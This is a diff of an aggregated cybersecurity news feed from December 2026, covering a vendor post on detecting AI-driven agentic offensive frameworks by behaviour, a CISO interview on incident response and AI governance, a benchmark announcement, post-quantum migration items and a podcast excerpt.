+### [Three Rules for Stopping ARTEX and Other Agentic Offensive Frameworks by Snehal Patel](https://www.vectra.ai/blog/three-rules-for-stopping-artex-and-other-agentic-offensive-frameworks)
+2026-12-04 · Vectra AI Blog · Vectra AI
+
+> Attacks will get quieter as AOFs mature, so their first steps will look like weak signals
+
+Indicators expire. Behavior doesn't. Here's how to stop the next one at machine speed.
+
+The FBI warned about ARTEX in November, and the security industry did what it always does: it published lists of user agents, folder names, domains and callback infrastructure.
+
+Those lists started going stale the day they were published. ARTEX forks rename their strings, rotate infrastructure and swap libraries, often weekly, and one is the same code under a new name. A list of known strings is yesterday's news.
+
+What doesn't go stale is what an attacker has to do once inside. Call home. Map the environment. Take credentials. Move. Act. That's true whether a person runs the attack or an agentic offensive framework (AOF) does, and it's where you win.
+
+Three rules for the AOF era
+
+AOFs such as ARTEX hand an intrusion to AI agents that plan it, run real attack tools and keep going until they reach a goal. The techniques aren't new. The scale and speed are.
+
+Rule 1: Assume they'll get in. The math says so.
+
+When an attack costs almost nothing to run, attackers run it everywhere. CrowdStrike watched one operator go after more than 200 organizations in 14 countries in 11 days (CrowdStrike). Most attempts fail. Some don't, and some of those reach privileged access in under three hours (FBI). Prevention still matters; just plan for the attacker who's already signed in.
+
+Rule 2: Shrink what they can find, all the time.
+
+AOFs make discovery free. Microsoft watched an agent go from a leaked secret to Key Vault exfiltration in about five minutes (Microsoft). When exposure is found in minutes, a quarterly review can't keep up. Exposed secrets, forgotten OAuth apps, excessive permissions and risky access paths need continuous attention.
+
+Rule 3: You can't automate on noise.
+
+Three forces are hitting the SOC at once. Attacks will get quieter as AOFs mature, so their first steps will look like weak signals. Detections will multiply as cheap attacks arrive in volume. And the time to respond keeps shrinking. The traditional process of alert, queue, analyst and ticket can't scale to that, and neither can automation built on weak signals.
+
+You need agents that investigate the weak signals humans never reach and, with the right context, turn them into a few high-fidelity ones. That's the signal you can safely automate on.
+
+What it takes to stop one
+
+1. Watch what attackers do, not what they're called
+
+Vectra AI's detections are built on behavior: AI models that recognize tunnels, reconnaissance, credential abuse, lateral movement and privilege changes, whatever tool performs them. A new fork doesn't need a new detection. Indicators such as JA4 fingerprints, user agents and domains add context, pointing to the likely tool and powering some hunts, and Vectra AI ships detections for the best-known frameworks. But a strategy that depends on such indicators only catches attacks someone has already seen.
+
+2. Stop looking through keyholes
+
+An AOF doesn't care where one security tool ends and the next begins. Vectra AI watches the network, Active Directory, Entra ID and Microsoft 365, and the cloud across Azure, AWS, GCP and OCI, and ties every detection to the account or host behind it. You see one attack instead of a dozen alerts in a dozen queues, along with the risky access paths and excessive permissions AOFs hunt for.
+
+3. Put agentic investigation where the signal is
+
+Many approaches put the AI downstream: the platform hands alerts to a separate AI tool. But the detection layer still sets its thresholds for a human queue, so the weak early signals of an attack are dropped before any investigation sees them.
+
+Vectra AI builds agentic investigation into the platform, next to the detections and the data behind them. Its agents work through many detections at once, add context such as role, privilege and normal behavior, run their own queries and return a verdict with a confidence level. Because every signal is judged in context, the platform can operate on far more weak signals than a human team could review. Sensitivity goes up, and false positives go down. High-confidence verdicts can trigger pre-approved containment; lower-confidence ones come with the checks needed to decide.
+
+What this looks like in real life
+
+Case 1: Caught early, judged right
+
+A commercial autonomous pentest platform, an AOF used legitimately, ran against an environment for three and a half hours. Vectra AI raised 15 detections and tied them to one host, the first more than two hours before the tool reached the domain controllers. Agentic Investigations identified the testing tool from DNS names and probe artifacts and returned "leaning benign, moderate confidence: verify before escalating." The agents knew not to shut down an authorized test.
+
+Case 2: A stolen key, used at machine speed
+
+An attacker used a stolen cloud workload credential the way an AOF does: fast, wide and relentless. No tool signature gave it away. The behavior did.
+
+Your to-do list for Monday
+
+Find exposed secrets before they do. Scan code and public apps, rotate what you find, and remove dormant OAuth apps and integrations. Gut check: which non-human identities could we revoke today?
+
+Take the easy targets off the internet: admin interfaces, public API specs and unpatched edge appliances.
+
+Check that the logs you're assuming are on, especially Entra sign-in, audit, service-principal and Graph activity logs.
+
+Make sure you can follow one attack from sign-in, through the network and into the cloud, in one view.
+
+Decide now what your automation may do. Gut check: what confidence do we need before it takes an action?
+
+The full implementation checklist is in our technical blog.
+
+The bottom line
+
+ARTEX won't be the last AOF. You won't win by chasing every new string. You win by shrinking what attackers can find, watching the behavior they can't avoid across every domain, and investigating every meaningful signal at machine speed so you act on the ones that matter. That's the approach Vectra AI was built on.
+
+Attackers have automated the attack. It's time to automate the defense.
+
+Read our technical blog for detection detail, or contact us to see Vectra AI in your environment.
+
+### [No Time for Theory: Four Lessons From a Hospitality CISO by Fabian Heiz](https://www.vectra.ai/blog/no-time-for-theory-four-lessons-from-a-hospitality-ciso)
+2026-12-04 · Vectra AI Blog · Vectra AI
+
+> Within minutes they have a first picture of the threat and of what the vendor actually does
+
+For ten years I was the CISO of a large Swiss retailer. I know the Friday afternoon alarm only too well. These days I sit on the other side of the table, and one of the best parts of the job is that I get to ask other CISOs how they actually do it.
+
+Recently I spent half an hour with Sascha Maier, CISO of SV Group. If you think hospitality is a quiet corner of cybersecurity, think again. Hotels, restaurants, catering, a small security team, high staff turnover, and a business where being helpful to strangers is the whole point. Sascha told me his team is seeing roughly five times more incidents than a year ago, and five times more partners getting breached.
+
+He has no time for theory. So I asked him the questions I used to get asked myself. Four of his answers stayed with me, and I think they are worth sharing with my peers.
+
+1. The slowest part of an incident isn't technical
+
+I asked Sascha where he loses the most time when the alarm goes off. I expected him to say analysis, or the decision to pull the plug on a service. He said neither.
+
+He gave me an example. A piece of software supports one of their business processes. The vendor of that software uses a subcontractor to process the data. The subcontractor got breached. Sascha's team picked it up through their third-party monitoring, so far so good. And then the real work started: what does this small component actually do? Which data goes through it? Who at our company owns it? And is that person still reachable on a Friday evening?
+
+"That takes brutally long," he told me. Not the forensics. The context.
+
+I had to smile, because I have lived this. You sit in the incident call and somebody says: "Oh, we use that too?" Or: "Ah, you changed that six weeks ago." Meanwhile legal is getting nervous and wants to know if a notification is due, and nobody can answer until someone explains what the thing does.
+
+Sascha's team did something very simple about it. Step one of their incident response process is now a situation picture: someone has to explain what the affected tool does and why it is integrated. Before anything else.
+
+It sounds basic. It is basic. And honestly, how many of us have it written down?
+
+2. One prompt across every tool, instead of one more big project
+
+This was the answer that surprised me most. I asked how his team uses AI on the defense side, and Sascha said it is already everyday business for them.
+
+When something comes in, the first move is to ask. Their AI is connected to a threat intelligence tool, so an analyst can simply type: what do you find right now about this company? Did they have a breach? Are they being mentioned anywhere? Within minutes they have a first picture of the threat and of what the vendor actually does.
+
+Then comes the bold part. His team looked at the classic route of pulling everything into one central SIEM or XDR integration, and decided against it. Instead, they extended the log retention inside each of their existing security tools and connected those tools through MCP, the Model Context Protocol. One prompt, for example "what do you find on this threat actor, this software, this IP address", goes out to all the tools and comes back as one combined picture.
+
+His reasoning is pure pragmatism. With a small team and alarms ringing every day, he cannot afford a long integration project. He needs the answer fast, and he needs the information to come to his people, with as few false positives as possible. "We have no resources to go hunting," he said. "It has to come to us."
+
+Is this the right design for every company? No. A regulated bank will answer that differently. But I like the question behind it: what is the shortest way from an alert to a full picture? That is what counts when attackers move in minutes.
+
+3. A phishing test is compliance. Awareness is a campaign.
+
+I know the awareness topic only too well. You run a phishing simulation, the click rate goes down, and a few weeks later it is back where it was. So I asked Sascha: are we simply expecting too much from our employees?
+
+I had touched his favorite subject. His view is clear: most companies run a phishing test and an e-learning and expect something to change. Nothing will change. People do the e-learning on Friday afternoon just before the deadline. And a phishing test that is badly introduced can even work against you, because people feel they were lured into a trap. He calls that compliance security.
+
+What he does instead is closer to marketing than to training. A real campaign has a logo, a claim, and it speaks to each audience in its own language. You talk to someone in a kitchen or behind a bar differently than to someone in the back office or on the executive board. And you tell stories, because people want to hear stories.
+
+My favorite example: for their deepfake campaign, the team got permission to deepfake their own CEO. Sign-ups for the launch broke their internal record.
+
+Every campaign has to answer just two questions for the employee:
+
+What's in it for me?
+
+What do I have to do?
+
+And he deliberately makes the link to private life. Fraud by email, phone, messaging apps, marketplace scams. If people learn something that protects their own family, they take it home, and they bring the habit back to work.
+
+One more thing I found smart. When he joined the company, right at the end of the pandemic, the business had other worries than security. So the very first thing he built was not a set of policies. It was an awareness strategy that explained the why. The rules came after.
+
+4. AI governance is security's second chance
+
+Many of us know the situation where security is called in at the very end, when the decision is already made. I wanted to know if it is the same with AI at SV Group. Can he ask the critical questions? Where does the data sit, who has which permissions, is there a stop button?
+
+His answer: they started early. In summer 2024 they formed a small group with legal, training, development, IT and security, and first looked at what was already in use. Out of that came what they call the AI Hub, with a member of the executive board at the table. They built a governance and a strategy for the whole group, and they report use cases to the board two or three times a year.
+
+The starting position was the classic one. Management says: open everything. Legal says: close everything. And here comes the sentence I wrote down:
+
+"Security has been given a new chance to position itself well here, and in my opinion many are sleeping through it."
+
+Because with a good concept, security is suddenly the one who brings both sides together. In their case that means clear guardrails, their own internal chat instance where employees can work freely, and external tools that are checked and then allowed. Employees across the company now come with their own ideas and their own vibe-coded solutions, and the team supports that instead of blocking it.
+
+He was also honest about the weak spot. The return on investment is still hard to measure, and many have not found it yet. But the need is there, and they have lighthouse projects running, from reducing food waste to supporting the sales team on tenders.
+
+For me this is the point where our job is changing. We carry two responsibilities now: defend the organization, and help it move forward. Sascha shows that you can do both, if you sit at the table from the first day and not at the end.
+
+What I take home
+
+I also asked Sascha about digital sovereignty, and I appreciated that he did not give me the conference answer. In his business, guests book through the big platforms and the big vendors set the standard. You cannot switch that off from one day to the next. Where he does have a choice, for example with smaller middleware and point-of-sale solutions, he looks for European products and checks where they are hosted. Swim with the big ones where you must, choose local where you can.
+
+So what stays with me? Technology, organization and people. When the three play together, it works. Sascha said it almost in passing, but everything he described fits into it:
+
+Visibility first: You have to notice that something is happening, and the information has to come to you.
+
+Context ready: Know what your tools do and who owns them, before the Friday afternoon call.
+
+People on board: In a business built on service and with high staff turnover, there is no chance without awareness.
+
+Prevention is right and important, but you can only push it so far, because the business has to run. The rest is seeing early and deciding fast.
+
+And one last thing. His team is ISO 27001 certified, so they are, as he put it, forced to improve. But what impressed me more is what he does voluntarily: he goes into team meetings across the business and tells people what really happened. That is how a culture starts.
+
+Thank you, Sascha, for the open conversation. To my fellow CISOs: which of these four would you sign, and where do you disagree? I am curious.
+
+### [Sierra completes 3 months of work in 2 days with Codex](https://openai.com/business/customer-stories/sierra-internal-ai-codex)
+2026-12-04 · OpenAI Blog
+
+> Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development
+
+Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development. Beyond supporting open enrollment and answering internal product and data questions, Pinecone generates meeting notes and agendas, helping teams prepare and stay on track. It also helps employees stay on top of code reviews and Slack messages.
+
 ### [AI at the Terrible Twos: Why Data Ownership Will Define the Next Era of Cybersecurity](https://www.trendmicro.com/en_us/research/26/l/ai-at-the-terrible-twos--why-data-ownership-will-define-the-next.html)
 2026-12-04 · Trend Micro SimplySecurity · TrendAI
 
@@ -122622,13 +121416,6 @@ AI agent identity is the mechanism for accountability.
 Data ownership is the foundation of the new digital civilization.
 
 And I believe cybersecurity is the industry that can bring all three together. Before we raise a superintelligent AI, we must first raise a civilized AI. And civilization begins with understanding that not everything is yours.
-
-### [Sierra completes 3 months of work in 2 days with Codex](https://openai.com/business/customer-stories/sierra-internal-ai-codex)
-2026-12-04 · OpenAI Blog
-
-> Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development
-
-Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development. Beyond supporting open enrollment and answering internal product and data questions, Pinecone generates meeting notes and agendas, helping teams prepare and stay on track. It also helps employees stay on top of code reviews and Slack messages.
 
 ### [Step one of post-quantum cryptography migration is knowing what you're running](https://webflow.sysdig.com/blog/step-one-of-post-quantum-migration-is-knowing-what-youre-running)
 2026-12-04 · Falco / Sysdig Blog · Falco / Sysdig
@@ -122847,176 +121634,6 @@ There's one thing to be said about all these vulnerabilities we're facing: In 20
 This ultimately becomes an architectural challenge, not a patching problem. Long-lived systems with new tech stacked on top of old, plus a patch cadence they can't handle, are a recipe for failure. The tech debt bill is coming due, and 2027 is when it lands. Until the rebuild is done, runtime visibility and behavior-based detections will be the bridge to modernization and resilience.
 
 To stay informed between our monthly wrap-ups, you can get the latest from the Sysdig TRT on our blog, or follow my bi-weekly security newsletter musings on LinkedIn.
-
-### [Three Rules for Stopping ARTEX and Other Agentic Offensive Frameworks by Snehal Patel](https://www.vectra.ai/blog/three-rules-for-stopping-artex-and-other-agentic-offensive-frameworks)
-2026-12-04 · Vectra AI Blog · Vectra AI
-
-> Attacks will get quieter as AOFs mature, so their first steps will look like weak signals
-
-Indicators expire. Behavior doesn't. Here's how to stop the next one at machine speed.
-
-The FBI warned about ARTEX in November, and the security industry did what it always does: it published lists of user agents, folder names, domains and callback infrastructure.
-
-Those lists started going stale the day they were published. ARTEX forks rename their strings, rotate infrastructure and swap libraries, often weekly, and one is the same code under a new name. A list of known strings is yesterday's news.
-
-What doesn't go stale is what an attacker has to do once inside. Call home. Map the environment. Take credentials. Move. Act. That's true whether a person runs the attack or an agentic offensive framework (AOF) does, and it's where you win.
-
-Three rules for the AOF era
-
-AOFs such as ARTEX hand an intrusion to AI agents that plan it, run real attack tools and keep going until they reach a goal. The techniques aren't new. The scale and speed are.
-
-Rule 1: Assume they'll get in. The math says so.
-
-When an attack costs almost nothing to run, attackers run it everywhere. CrowdStrike watched one operator go after more than 200 organizations in 14 countries in 11 days (CrowdStrike). Most attempts fail. Some don't, and some of those reach privileged access in under three hours (FBI). Prevention still matters; just plan for the attacker who's already signed in.
-
-Rule 2: Shrink what they can find, all the time.
-
-AOFs make discovery free. Microsoft watched an agent go from a leaked secret to Key Vault exfiltration in about five minutes (Microsoft). When exposure is found in minutes, a quarterly review can't keep up. Exposed secrets, forgotten OAuth apps, excessive permissions and risky access paths need continuous attention.
-
-Rule 3: You can't automate on noise.
-
-Three forces are hitting the SOC at once. Attacks will get quieter as AOFs mature, so their first steps will look like weak signals. Detections will multiply as cheap attacks arrive in volume. And the time to respond keeps shrinking. The traditional process of alert, queue, analyst and ticket can't scale to that, and neither can automation built on weak signals.
-
-You need agents that investigate the weak signals humans never reach and, with the right context, turn them into a few high-fidelity ones. That's the signal you can safely automate on.
-
-What it takes to stop one
-
-1. Watch what attackers do, not what they're called
-
-Vectra AI's detections are built on behavior: AI models that recognize tunnels, reconnaissance, credential abuse, lateral movement and privilege changes, whatever tool performs them. A new fork doesn't need a new detection. Indicators such as JA4 fingerprints, user agents and domains add context, pointing to the likely tool and powering some hunts, and Vectra AI ships detections for the best-known frameworks. But a strategy that depends on such indicators only catches attacks someone has already seen.
-
-2. Stop looking through keyholes
-
-An AOF doesn't care where one security tool ends and the next begins. Vectra AI watches the network, Active Directory, Entra ID and Microsoft 365, and the cloud across Azure, AWS, GCP and OCI, and ties every detection to the account or host behind it. You see one attack instead of a dozen alerts in a dozen queues, along with the risky access paths and excessive permissions AOFs hunt for.
-
-3. Put agentic investigation where the signal is
-
-Many approaches put the AI downstream: the platform hands alerts to a separate AI tool. But the detection layer still sets its thresholds for a human queue, so the weak early signals of an attack are dropped before any investigation sees them.
-
-Vectra AI builds agentic investigation into the platform, next to the detections and the data behind them. Its agents work through many detections at once, add context such as role, privilege and normal behavior, run their own queries and return a verdict with a confidence level. Because every signal is judged in context, the platform can operate on far more weak signals than a human team could review. Sensitivity goes up, and false positives go down. High-confidence verdicts can trigger pre-approved containment; lower-confidence ones come with the checks needed to decide.
-
-What this looks like in real life
-
-Case 1: Caught early, judged right
-
-A commercial autonomous pentest platform, an AOF used legitimately, ran against an environment for three and a half hours. Vectra AI raised 15 detections and tied them to one host, the first more than two hours before the tool reached the domain controllers. Agentic Investigations identified the testing tool from DNS names and probe artifacts and returned "leaning benign, moderate confidence: verify before escalating." The agents knew not to shut down an authorized test.
-
-Case 2: A stolen key, used at machine speed
-
-An attacker used a stolen cloud workload credential the way an AOF does: fast, wide and relentless. No tool signature gave it away. The behavior did.
-
-Your to-do list for Monday
-
-Find exposed secrets before they do. Scan code and public apps, rotate what you find, and remove dormant OAuth apps and integrations. Gut check: which non-human identities could we revoke today?
-
-Take the easy targets off the internet: admin interfaces, public API specs and unpatched edge appliances.
-
-Check that the logs you're assuming are on, especially Entra sign-in, audit, service-principal and Graph activity logs.
-
-Make sure you can follow one attack from sign-in, through the network and into the cloud, in one view.
-
-Decide now what your automation may do. Gut check: what confidence do we need before it takes an action?
-
-The full implementation checklist is in our technical blog.
-
-The bottom line
-
-ARTEX won't be the last AOF. You won't win by chasing every new string. You win by shrinking what attackers can find, watching the behavior they can't avoid across every domain, and investigating every meaningful signal at machine speed so you act on the ones that matter. That's the approach Vectra AI was built on.
-
-Attackers have automated the attack. It's time to automate the defense.
-
-Read our technical blog for detection detail, or contact us to see Vectra AI in your environment.
-
-### [No Time for Theory: Four Lessons From a Hospitality CISO by Fabian Heiz](https://www.vectra.ai/blog/no-time-for-theory-four-lessons-from-a-hospitality-ciso)
-2026-12-04 · Vectra AI Blog · Vectra AI
-
-> Within minutes they have a first picture of the threat and of what the vendor actually does
-
-For ten years I was the CISO of a large Swiss retailer. I know the Friday afternoon alarm only too well. These days I sit on the other side of the table, and one of the best parts of the job is that I get to ask other CISOs how they actually do it.
-
-Recently I spent half an hour with Sascha Maier, CISO of SV Group. If you think hospitality is a quiet corner of cybersecurity, think again. Hotels, restaurants, catering, a small security team, high staff turnover, and a business where being helpful to strangers is the whole point. Sascha told me his team is seeing roughly five times more incidents than a year ago, and five times more partners getting breached.
-
-He has no time for theory. So I asked him the questions I used to get asked myself. Four of his answers stayed with me, and I think they are worth sharing with my peers.
-
-1. The slowest part of an incident isn't technical
-
-I asked Sascha where he loses the most time when the alarm goes off. I expected him to say analysis, or the decision to pull the plug on a service. He said neither.
-
-He gave me an example. A piece of software supports one of their business processes. The vendor of that software uses a subcontractor to process the data. The subcontractor got breached. Sascha's team picked it up through their third-party monitoring, so far so good. And then the real work started: what does this small component actually do? Which data goes through it? Who at our company owns it? And is that person still reachable on a Friday evening?
-
-"That takes brutally long," he told me. Not the forensics. The context.
-
-I had to smile, because I have lived this. You sit in the incident call and somebody says: "Oh, we use that too?" Or: "Ah, you changed that six weeks ago." Meanwhile legal is getting nervous and wants to know if a notification is due, and nobody can answer until someone explains what the thing does.
-
-Sascha's team did something very simple about it. Step one of their incident response process is now a situation picture: someone has to explain what the affected tool does and why it is integrated. Before anything else.
-
-It sounds basic. It is basic. And honestly, how many of us have it written down?
-
-2. One prompt across every tool, instead of one more big project
-
-This was the answer that surprised me most. I asked how his team uses AI on the defense side, and Sascha said it is already everyday business for them.
-
-When something comes in, the first move is to ask. Their AI is connected to a threat intelligence tool, so an analyst can simply type: what do you find right now about this company? Did they have a breach? Are they being mentioned anywhere? Within minutes they have a first picture of the threat and of what the vendor actually does.
-
-Then comes the bold part. His team looked at the classic route of pulling everything into one central SIEM or XDR integration, and decided against it. Instead, they extended the log retention inside each of their existing security tools and connected those tools through MCP, the Model Context Protocol. One prompt, for example "what do you find on this threat actor, this software, this IP address", goes out to all the tools and comes back as one combined picture.
-
-His reasoning is pure pragmatism. With a small team and alarms ringing every day, he cannot afford a long integration project. He needs the answer fast, and he needs the information to come to his people, with as few false positives as possible. "We have no resources to go hunting," he said. "It has to come to us."
-
-Is this the right design for every company? No. A regulated bank will answer that differently. But I like the question behind it: what is the shortest way from an alert to a full picture? That is what counts when attackers move in minutes.
-
-3. A phishing test is compliance. Awareness is a campaign.
-
-I know the awareness topic only too well. You run a phishing simulation, the click rate goes down, and a few weeks later it is back where it was. So I asked Sascha: are we simply expecting too much from our employees?
-
-I had touched his favorite subject. His view is clear: most companies run a phishing test and an e-learning and expect something to change. Nothing will change. People do the e-learning on Friday afternoon just before the deadline. And a phishing test that is badly introduced can even work against you, because people feel they were lured into a trap. He calls that compliance security.
-
-What he does instead is closer to marketing than to training. A real campaign has a logo, a claim, and it speaks to each audience in its own language. You talk to someone in a kitchen or behind a bar differently than to someone in the back office or on the executive board. And you tell stories, because people want to hear stories.
-
-My favorite example: for their deepfake campaign, the team got permission to deepfake their own CEO. Sign-ups for the launch broke their internal record.
-
-Every campaign has to answer just two questions for the employee:
-
-What's in it for me?
-
-What do I have to do?
-
-And he deliberately makes the link to private life. Fraud by email, phone, messaging apps, marketplace scams. If people learn something that protects their own family, they take it home, and they bring the habit back to work.
-
-One more thing I found smart. When he joined the company, right at the end of the pandemic, the business had other worries than security. So the very first thing he built was not a set of policies. It was an awareness strategy that explained the why. The rules came after.
-
-4. AI governance is security's second chance
-
-Many of us know the situation where security is called in at the very end, when the decision is already made. I wanted to know if it is the same with AI at SV Group. Can he ask the critical questions? Where does the data sit, who has which permissions, is there a stop button?
-
-His answer: they started early. In summer 2024 they formed a small group with legal, training, development, IT and security, and first looked at what was already in use. Out of that came what they call the AI Hub, with a member of the executive board at the table. They built a governance and a strategy for the whole group, and they report use cases to the board two or three times a year.
-
-The starting position was the classic one. Management says: open everything. Legal says: close everything. And here comes the sentence I wrote down:
-
-"Security has been given a new chance to position itself well here, and in my opinion many are sleeping through it."
-
-Because with a good concept, security is suddenly the one who brings both sides together. In their case that means clear guardrails, their own internal chat instance where employees can work freely, and external tools that are checked and then allowed. Employees across the company now come with their own ideas and their own vibe-coded solutions, and the team supports that instead of blocking it.
-
-He was also honest about the weak spot. The return on investment is still hard to measure, and many have not found it yet. But the need is there, and they have lighthouse projects running, from reducing food waste to supporting the sales team on tenders.
-
-For me this is the point where our job is changing. We carry two responsibilities now: defend the organization, and help it move forward. Sascha shows that you can do both, if you sit at the table from the first day and not at the end.
-
-What I take home
-
-I also asked Sascha about digital sovereignty, and I appreciated that he did not give me the conference answer. In his business, guests book through the big platforms and the big vendors set the standard. You cannot switch that off from one day to the next. Where he does have a choice, for example with smaller middleware and point-of-sale solutions, he looks for European products and checks where they are hosted. Swim with the big ones where you must, choose local where you can.
-
-So what stays with me? Technology, organization and people. When the three play together, it works. Sascha said it almost in passing, but everything he described fits into it:
-
-Visibility first: You have to notice that something is happening, and the information has to come to you.
-
-Context ready: Know what your tools do and who owns them, before the Friday afternoon call.
-
-People on board: In a business built on service and with high staff turnover, there is no chance without awareness.
-
-Prevention is right and important, but you can only push it so far, because the business has to run. The rest is seeing early and deciding fast.
-
-And one last thing. His team is ISO 27001 certified, so they are, as he put it, forced to improve. But what impressed me more is what he does voluntarily: he goes into team meetings across the business and tells people what really happened. That is how a culture starts.
-
-Thank you, Sascha, for the open conversation. To my fellow CISOs: which of these four would you sign, and where do you disagree? I am curious.
 
 ### [David Steward Net Worth](https://news.google.com/rss/articles/CBMioAFBVV95cUxNeDl0bnpHR25IeWtCVWQ1eWIyNjhLNU1md1g4Q2VpUnFyNVVXNmtzLVg2RVllZzZTaUJ1ZVgtejA4TUtaZ214ejF0ZV9XalNwcDNjUlRnMHgycW5EaTdiZXYxMVJhU1NhQ1ZMNEJTbldQMm02bXVZNWlKSGtHb0haT1RsYlNiWWk1MWN2Sjc5cFhvblNRWmliZS1jak5pSWJZ?oc=5)
 2026-12-03 · Google News: WWT · WWT
@@ -123634,6 +122251,9 @@ To learn more about Microsoft Security solutions, visit our website. Bookmark th
 
 The post What’s new in Microsoft Security: December 2026 appeared first on Microsoft Security Blog.
 
+### [PwC Africa Digital Trust Insights 2027: cyber budgets and AI](https://news.google.com/rss/articles/CBMia0FVX3lxTFBKSmdBUkhnZzBLQWxkVXpBUmVRWnREcURDc0FzbUdQRXRxa0EwMmZqZjdZNms4OE56MjN6NEpyZ3kydXVhX1J0MzJyNWhVZ0NodUU1YVQ1VTczY0FpREF4SnhkbXRDYjBVTEtz?oc=5)
+2026-12-03 · Google News: PwC · PwC
+
 ### [Accenture Federal Services Names Former CMS CIO Patrick Newbold Managing Director](https://news.google.com/rss/articles/CBMirwFBVV95cUxOZVJLN1RUREMwS0F6T3hleE5HaXRIQ2FGRVRTYWdqTGR0aGpSQTg2ZHdlYURCYTlNWFpKbFRVemVrZXVTcTRmcU92SmZqUURCQU1VUUYweDJlT2YwWnVpZWw3ZjZyQ05RUnNsSFZqOUNjODdYdFYyNE42bV90VGZFQ0J0ZUEwRG5qSEdwSi14RXRnOXlBRm00UG9CVmtsanZub0FXUDlpUmhtY3BKTjZn?oc=5)
 2026-12-03 · Google News: Accenture · Accenture
 
@@ -123941,19 +122561,6 @@ If you run Sentinel today, adding Delinea gives you two things at once. The Deli
 
 The Delinea Platform Sentinel Solution is available now in the Microsoft Sentinel content hub and the Microsoft Marketplace. It’s also listed in the Microsoft Intelligent Security Association (MISA) Member Catalog. Setup guidance is in the Delinea documentation.
 
-### [AI Just Stress-Tested Post-Quantum Cryptography. Don’t Pause. Accelerate.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/ai-just-stress-tested-post-quantum-cryptography-don-t-pause-accelerate.html?source=rss)
-2026-12-03 · Cisco Newsroom · Cisco Security
-
-> Zhuoran Yang Amin Karbasi Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents...
-
-Zhuoran Yang
-
-Amin Karbasi
-
-Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do
-
-Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents across security analysis, exploitation, defense, and vulnerability remediation. Today, Cisco Foundation AI is releasing Sec-ACE, an open benchmark that tests.....
-
 ### [The Journey from Active Military Service to Cisco](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/the-journey-from-active-military-service-to-cisco.html?source=rss)
 2026-12-03 · Cisco Newsroom · Cisco Security
 
@@ -124014,6 +122621,19 @@ Exploring Cisco’s Career Playground and Discovering My Path
 Related links
 
 Military and Veterans Careers at Cisco
+
+### [AI Just Stress-Tested Post-Quantum Cryptography. Don’t Pause. Accelerate.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/ai-just-stress-tested-post-quantum-cryptography-don-t-pause-accelerate.html?source=rss)
+2026-12-03 · Cisco Newsroom · Cisco Security
+
+> Zhuoran Yang Amin Karbasi Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents...
+
+Zhuoran Yang
+
+Amin Karbasi
+
+Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do
+
+Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents across security analysis, exploitation, defense, and vulnerability remediation. Today, Cisco Foundation AI is releasing Sec-ACE, an open benchmark that tests.....
 
 ### [Project Quantum Leap: Cloudflare will be fully post-quantum in 2027](https://blog.cloudflare.com/project-quantum-leap/)
 2026-12-03 · Cloudflare Security · Cloudflare
@@ -124164,9 +122784,6 @@ In Benamram’s example, a lawyer could ask how Pillsbury handled a particular p
 ### [AI is raising the stakes for cybersecurity—and reshaping spending](https://news.google.com/rss/articles/CBMi3AFBVV95cUxNdGtPMWZMQXktVXpvVURXS25zTWt6WjJJbHZ1MEgxQU1salJaSzc1bTJuZF9wVDRDLUczS203RXlKOUxKc2tlU3dfZUpFeGRGZzRERjZmTHhZd1dBNGZKczhqWFRXUlJORXBJTXVSUEtNejBxUGFUM09WdWpRNG5aME56YVo3NS1HR1dpTWpuWWpzUVJrN2lReW53ekxrNXVNand2SzdubHN4dk01cGUtWWQ3ZmhiS2p5TWFMMEc2Z193TUE4MmNTdnJDVzZaWWE2bFBSeXYtUDFuNnBV?oc=5)
 2026-12-03 · Google News: Deloitte · Deloitte
 
-### [EY survey: Organizations with connected AI agent controls more likely to report greater savings and to reinvest in growth](https://news.google.com/rss/articles/CBMi9AFBVV95cUxQUmoxaV9iZzBPYjhXS3pKSEV5cm1ZSDdnRTJNXy05NXhzeDh1MTROcEtsbVM4MERwdkJJVm5SMzFtTHlZYTNDOTRoTUR2TDk3aEpDTWl0bzdFa3dNN01vNzdSZ0paN0psQ1c2OTVTVmRkOFBvVGlWRXNSXzZWTHFERWxyMUU1a2RfckYxU3dFZDB0ZDNHclJnMXdYYlE0MWpSZmZwRE15emxwekFIMFMyTEdISzdDNXBBaFozVE5TUU1vOTYzYzJOVWxmX2FoSkQ5OWZJVFo2VGlsVkxTX3RmZGFyNlVheG1vRnB5V1dMNWNJMWN4?oc=5)
-2026-12-03 · Google News: EY · EY
-
 ### [Is the most powerful AI model always the right one?](https://thecyberwire.com/podcasts/ai-security-brief/17/notes)
 2026-12-03 · The CyberWire
 
@@ -124309,67 +122926,6 @@ Knocknoc removes the attack surface of your assets.
 
 Right then, you know what? I think it's time to dip into the postbag to see what listeners are saying. And we've got one here that has come in from Daniel K., who writes, "Dear Smashing Security team, it was the early days of COVID when somebody posted on Twitter an episode of the show." It was one of the Facebook bashing sessions with Maria. Well, to be fair, that only narrows it down to about 80% of our episodes. I was so hooked, says Daniel, that I knew, even though back then you already had a lot of episodes, I just had to listen from the very beginning. Wow, the very beginning. That's brave, Daniel. Some of those early episodes sound like they were recorded inside a biscuit tin at the bottom of a well. Sorry about that. I listened to your pre-COVID episodes mostly during COVID, I listened to the during-COVID episodes after COVID, so that was interesting. Okay, Daniel, so you've been living in some sort of podcast time warp. You'd be out jogging in 2023, I suppose, hearing me confidently say, "I'm sure this will all blow over in a couple of weeks." Anyway, they got me through a lot and offered a lot of laughter when in dire need. Oh, that's very kind of you. Yesterday though, I caught up and now I'm hopping mad because I need to find a new podcast to listen to during running and chores. After almost 500 episodes, I almost feel that I know you. Mind you, says Daniel, he is still on the fence about whether Joe is an AI or not. Well, here's the thing, Daniel — if he is an AI, he's an AI that eats a lot of the biscuits in the house, and he also ate 3 of the 4 donuts which were left on the dining table yesterday. Joe, by the way, you have to, because it's in your contract. Blink twice if you're being held in a data centre. "Keep it up until you 